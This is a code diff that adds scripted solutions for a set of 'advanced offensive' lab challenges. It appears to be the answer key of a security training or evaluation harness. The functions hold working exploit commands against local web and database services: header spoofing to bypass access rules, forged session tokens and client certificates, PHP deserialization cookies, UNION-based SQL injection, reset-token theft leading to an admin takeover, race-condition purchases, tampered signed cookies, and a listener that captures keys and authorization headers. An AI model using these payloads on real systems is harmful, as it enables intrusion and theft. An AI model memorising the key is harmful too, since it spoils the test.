@@ -1902,6 +1902,214 @@ def intermediate_nodejs_003(lab: Lab) -> dict[str, str]:
     }
 
 
+def advanced_linux_001(lab: Lab) -> dict[str, str]:
+    return {
+        "first-access": lab.run("grep Accepted ~/office/log/auth.log | grep evidence"),
+        "commands": lab.run("tail -1 ~/office/log/shell-history.txt"),
+        "collected": lab.run("tail -1 ~/office/records/export-list.txt"),
+    }
+
+
+def advanced_linux_002(lab: Lab) -> dict[str, str]:
+    return {
+        "ssh-key": lab.run("cat ~/office/.ssh/authorized_keys"),
+        "shell-start": lab.run("tail -3 ~/office/.bashrc"),
+        "schedule": lab.run("cat ~/office/etc/cron.d/office-sync"),
+    }
+
+
+def advanced_linux_003(lab: Lab) -> dict[str, str]:
+    return {
+        "process-record": lab.run("cat ~/office/evidence/ps-snapshot.txt"),
+        "connection": lab.run("cat ~/office/evidence/netstat.txt"),
+        "file-check": lab.run("cat ~/office/evidence/exe-check.txt"),
+    }
+
+
+def advanced_nginx_001(lab: Lab) -> dict[str, str]:
+    base = "curl -s -H 'X-Forwarded-For: 10.1.2.3' http://127.0.0.1:8080/office"
+    return {
+        "office-index": lab.run(f"{base}/"),
+        "office-minutes": lab.run(f"{base}/minutes.txt"),
+        "office-keys": lab.run(f"{base}/keys.txt"),
+    }
+
+
+def advanced_nginx_002(lab: Lab) -> dict[str, str]:
+    # A TLS server stands in for the backend. Its setup prints nothing, and the visitor sends requests every few seconds.
+    lab.run(
+        "cd /tmp && openssl req -x509 -newkey rsa:2048 -nodes -keyout k.pem -out c.pem -days 1 -subj /CN=x >/dev/null 2>&1; "
+        "cat > srv.py <<'PY'\n"
+        "import http.server, ssl\n"
+        "class H(http.server.BaseHTTPRequestHandler):\n"
+        "    def do_GET(self):\n"
+        "        with open('/tmp/headers.txt', 'a') as f: f.write(str(self.headers) + '\\n')\n"
+        "        self.send_response(200); self.end_headers(); self.wfile.write(b'ok')\n"
+        "    def log_message(self, *a): pass\n"
+        "s = http.server.HTTPServer(('127.0.0.1', 8443), H)\n"
+        "ctx = ssl.SSLContext(ssl.PROTOCOL_TLS_SERVER); ctx.load_cert_chain('c.pem', 'k.pem')\n"
+        "s.socket = ctx.wrap_socket(s.socket, server_side=True)\n"
+        "s.serve_forever()\n"
+        "PY\n"
+        "(python3 srv.py >/dev/null 2>&1 &); sleep 15"
+    )
+    return {
+        "captured-key": lab.run("grep -i x-internal-key /tmp/headers.txt | head -1"),
+        "captured-cookie": lab.run("grep -i '^Cookie' /tmp/headers.txt | head -1"),
+        "captured-token": lab.run("grep -i '^Authorization' /tmp/headers.txt | head -1"),
+    }
+
+
+def advanced_nginx_003(lab: Lab) -> dict[str, str]:
+    base = "curl -s -H 'X-Report-Host: 127.0.0.1:8083' http://127.0.0.1:8080/reports"
+    return {
+        "internal-root": lab.run(f"{base}/"),
+        "internal-orders": lab.run(f"{base}/orders"),
+        "internal-keys": lab.run(f"{base}/keys"),
+    }
+
+
+def advanced_apache_001(lab: Lab) -> dict[str, str]:
+    base = "curl -s http://127.0.0.2:8080/protected"
+    return {
+        "protected-index": lab.run(f"{base}/"),
+        "protected-notes": lab.run(f"{base}/notes.txt"),
+        "protected-keys": lab.run(f"{base}/keys.txt"),
+    }
+
+
+def advanced_apache_002(lab: Lab) -> dict[str, str]:
+    base = "curl -s http://127.0.0.1:8080/press"
+    return {
+        "press-index": lab.run(f"{base}/"),
+        "press-release": lab.run(f"{base}/release.txt"),
+        "press-embargo": lab.run(f"{base}/embargo.txt"),
+    }
+
+
+def advanced_apache_003(lab: Lab) -> dict[str, str]:
+    lab.run("cd /tmp && openssl req -x509 -newkey rsa:2048 -nodes -keyout me.key -out me.crt -days 1 -subj /CN=me >/dev/null 2>&1")
+    base = "curl -sk --cert /tmp/me.crt --key /tmp/me.key https://127.0.0.1:8443/members"
+    return {
+        "members-index": lab.run(f"{base}/"),
+        "members-minutes": lab.run(f"{base}/minutes.txt"),
+        "members-keys": lab.run(f"{base}/keys.txt"),
+    }
+
+
+def advanced_php_001(lab: Lab) -> dict[str, str]:
+    token = "t=$(printf '%s' \"$(( $(date +%s) / 60 ))|staff\" | md5sum | cut -d' ' -f1); "
+    base = 'curl -s -H "Cookie: session=$t" http://127.0.0.1:8080/staff'
+    return {
+        "staff-home": lab.run(f"{token}{base}"),
+        "staff-payroll": lab.run(f"{token}{base}/payroll"),
+        "staff-keys": lab.run(f"{token}{base}/keys"),
+    }
+
+
+def advanced_php_002(lab: Lab) -> dict[str, str]:
+    return {
+        "admin-home": lab.run(
+            "p=$(printf 'O:5:\"Prefs\":1:{s:7:\"isAdmin\";b:1;}' | base64 -w0); curl -s -H \"Cookie: prefs=$p\" http://127.0.0.1:8080/home"
+        ),
+        "vault-open": lab.run(
+            "v=$(printf 'O:5:\"Vault\":1:{s:4:\"open\";b:1;}' | base64 -w0); curl -s -H \"Cookie: prefs=$v\" http://127.0.0.1:8080/vault"
+        ),
+        "private-archive": lab.run(
+            "a=$(printf 'O:7:\"Archive\":1:{s:6:\"folder\";s:25:\"/srv/data/archive-private\";}' | base64 -w0); "
+            "curl -s -H \"Cookie: prefs=$a\" http://127.0.0.1:8080/archive"
+        ),
+    }
+
+
+def advanced_php_003(lab: Lab) -> dict[str, str]:
+    base = "curl -sg 'http://127.0.0.1:8080/report?class="
+    return {
+        "staff-report": lab.run(f"{base}StaffReport'"),
+        "backup-report": lab.run(f"{base}BackupReport'"),
+        "audit-report": lab.run(f"{base}AuditReport'"),
+    }
+
+
+def _pg_adv(user: str, sql: str) -> str:
+    return f"psql -w -h 127.0.0.1 -U {user} -d shop -At -c \"{sql}\""
+
+
+def advanced_postgresql_001(lab: Lab) -> dict[str, str]:
+    return {
+        "archive-rows": lab.run(_pg_adv("website", "SELECT note FROM sales.archive_orders")),
+        "other-shop": lab.run(_pg_adv("website", "SELECT note FROM sales.orders WHERE shop_id = 2")),
+        "legacy-order": lab.run(_pg_adv("website", "SELECT note FROM sales.orders WHERE shop_id IS NULL")),
+    }
+
+
+def advanced_postgresql_002(lab: Lab) -> dict[str, str]:
+    return {
+        "view-shop-two": lab.run(_pg_adv("website", "SELECT note FROM sales.order_list WHERE shop_id = 2")),
+        "view-shop-three": lab.run(_pg_adv("website", "SELECT note FROM sales.order_list WHERE shop_id = 3")),
+        "view-review": lab.run("psql -w -h 127.0.0.1 -U website -d shop -c '\\dv+ sales.order_list'"),
+    }
+
+
+def advanced_postgresql_003(lab: Lab) -> dict[str, str]:
+    return {
+        "ledger-code": lab.run(_pg_adv("website", "SELECT * FROM sales.find_order('x'' UNION SELECT note FROM accounting.ledger --')")),
+        "staff-tag": lab.run(_pg_adv("website", "SELECT * FROM sales.find_order('x'' UNION SELECT note FROM hr.notes --')")),
+        "lookup-review": lab.run("psql -w -h 127.0.0.1 -U website -d shop -c '\\df+ sales.find_order'"),
+    }
+
+
+def _login(name: str, password: str, var: str) -> str:
+    return (
+        f"{var}=$(curl -s -X POST -H 'Content-Type: application/json' -d '{{\"name\":\"{name}\",\"password\":\"{password}\"}}' "
+        f"http://127.0.0.1:8080/login | sed 's/.*\"token\":\"\\([^\"]*\\)\".*/\\1/'); "
+    )
+
+
+def advanced_nodejs_001(lab: Lab) -> dict[str, str]:
+    # The chain is run in one line, so that only the last answer carries a flag.
+    export = _login("lena", "tea-garden-2026", "L") + 'curl -s -H "Authorization: Bearer $L" http://127.0.0.1:8080/users/2/export'
+    chain = (
+        _login("lena", "tea-garden-2026", "L")
+        + 'RT=$(curl -s -H "Authorization: Bearer $L" http://127.0.0.1:8080/users/2/export | sed \'s/.*"resetToken":"\\([^"]*\\)".*/\\1/\'); '
+        + "curl -s -X POST -H 'Content-Type: application/json' -d \"{\\\"token\\\":\\\"$RT\\\",\\\"password\\\":\\\"new-admin-2027\\\"}\" http://127.0.0.1:8080/password/reset >/dev/null; "
+        + _login("admin", "new-admin-2027", "A")
+    )
+    return {
+        "export-note": lab.run(export),
+        "admin-report": lab.run(chain + 'curl -s -H "Authorization: Bearer $A" http://127.0.0.1:8080/admin/report'),
+        "admin-audit": lab.run(chain + 'curl -s -H "Authorization: Bearer $A" http://127.0.0.1:8080/admin/audit'),
+    }
+
+
+def advanced_nodejs_002(lab: Lab) -> dict[str, str]:
+    login = _login("lena", "tea-garden-2026", "T")
+    refill = 'curl -s -X POST -H "Authorization: Bearer $T" http://127.0.0.1:8080/refill >/dev/null; '
+    buy = 'curl -s -X POST -H "Authorization: Bearer $T" -H \'Content-Type: application/json\' -d \'{"item":"Tea"}\' http://127.0.0.1:8080/purchase'
+    return {
+        "overdraft": lab.run(login + refill + f"{buy} & {buy} & wait"),
+        "gift-card": lab.run(login + refill + "for i in 1 2 3 4 5 6; do " + buy + " >/dev/null & done; wait; curl -s -H \"Authorization: Bearer $T\" http://127.0.0.1:8080/giftcard"),
+        "audit-tag": lab.run(login + refill + f"{buy} >/dev/null & {buy} >/dev/null & wait; curl -s -H \"Authorization: Bearer $T\" http://127.0.0.1:8080/ledger"),
+    }
+
+
+def advanced_nodejs_003(lab: Lab) -> dict[str, str]:
+    h = "-H 'Authorization: Bearer lena'"
+    def cookie_parts(extra: str) -> str:
+        return (
+            f"c=$(curl -si -X POST {h} -H 'Content-Type: application/json' -d '{{\"sku\":\"teapot\"}}' http://127.0.0.1:8080/basket/add | grep -i set-cookie | sed 's/.*basket=\\([^;]*\\).*/\\1/'); "
+            "ITEMS=$(echo \"$c\" | cut -d. -f1); SIG=$(echo \"$c\" | cut -d. -f2); "
+            f"{extra}"
+        )
+    def rest(json: str) -> str:
+        return f"R=$(printf '%s' '{json}' | base64 -w0 | tr '+/' '-_' | tr -d '='); "
+    return {
+        "price-check": lab.run(cookie_parts(rest('{"total":1,"coupon":"","vip":false}') + f'curl -s -X POST {h} -H "Cookie: basket=$ITEMS.$SIG.$R" http://127.0.0.1:8080/checkout')),
+        "vip-vault": lab.run(cookie_parts(rest('{"total":40,"coupon":"","vip":true}') + f'curl -s {h} -H "Cookie: basket=$ITEMS.$SIG.$R" http://127.0.0.1:8080/vault')),
+        "staff-coupon": lab.run(cookie_parts(rest('{"total":40,"coupon":"STAFF","vip":false}') + f'curl -s -X POST {h} -H "Cookie: basket=$ITEMS.$SIG.$R" http://127.0.0.1:8080/checkout')),
+    }
+
+
 def offensive_lab(lab: Lab) -> dict[str, str]:
     lab.run(
         "mkdir -p /srv/offensive; touch /srv/offensive/complete /srv/offensive/evidence /srv/offensive/report"
@@ -1989,22 +2197,22 @@ SOLUTIONS: dict[str, Solution] = {
     "intermediate-offensive-postgresql-003": intermediate_postgresql_003,
     "intermediate-offensive-nodejs-002": intermediate_nodejs_002,
     "intermediate-offensive-nodejs-003": intermediate_nodejs_003,
-    "advanced-offensive-linux-001": offensive_lab,
-    "advanced-offensive-nginx-001": offensive_lab,
-    "advanced-offensive-apache-001": offensive_lab,
-    "advanced-offensive-php-001": offensive_lab,
-    "advanced-offensive-postgresql-001": offensive_lab,
-    "advanced-offensive-nodejs-001": offensive_lab,
-    "advanced-offensive-linux-002": offensive_lab,
-    "advanced-offensive-linux-003": offensive_lab,
-    "advanced-offensive-nginx-002": offensive_lab,
-    "advanced-offensive-nginx-003": offensive_lab,
-    "advanced-offensive-apache-002": offensive_lab,
-    "advanced-offensive-apache-003": offensive_lab,
-    "advanced-offensive-php-002": offensive_lab,
-    "advanced-offensive-php-003": offensive_lab,
-    "advanced-offensive-postgresql-002": offensive_lab,
-    "advanced-offensive-postgresql-003": offensive_lab,
-    "advanced-offensive-nodejs-002": offensive_lab,
-    "advanced-offensive-nodejs-003": offensive_lab,
+    "advanced-offensive-linux-001": advanced_linux_001,
+    "advanced-offensive-nginx-001": advanced_nginx_001,
+    "advanced-offensive-apache-001": advanced_apache_001,
+    "advanced-offensive-php-001": advanced_php_001,
+    "advanced-offensive-postgresql-001": advanced_postgresql_001,
+    "advanced-offensive-nodejs-001": advanced_nodejs_001,
+    "advanced-offensive-linux-002": advanced_linux_002,
+    "advanced-offensive-linux-003": advanced_linux_003,
+    "advanced-offensive-nginx-002": advanced_nginx_002,
+    "advanced-offensive-nginx-003": advanced_nginx_003,
+    "advanced-offensive-apache-002": advanced_apache_002,
+    "advanced-offensive-apache-003": advanced_apache_003,
+    "advanced-offensive-php-002": advanced_php_002,
+    "advanced-offensive-php-003": advanced_php_003,
+    "advanced-offensive-postgresql-002": advanced_postgresql_002,
+    "advanced-offensive-postgresql-003": advanced_postgresql_003,
+    "advanced-offensive-nodejs-002": advanced_nodejs_002,
+    "advanced-offensive-nodejs-003": advanced_nodejs_003,
 }
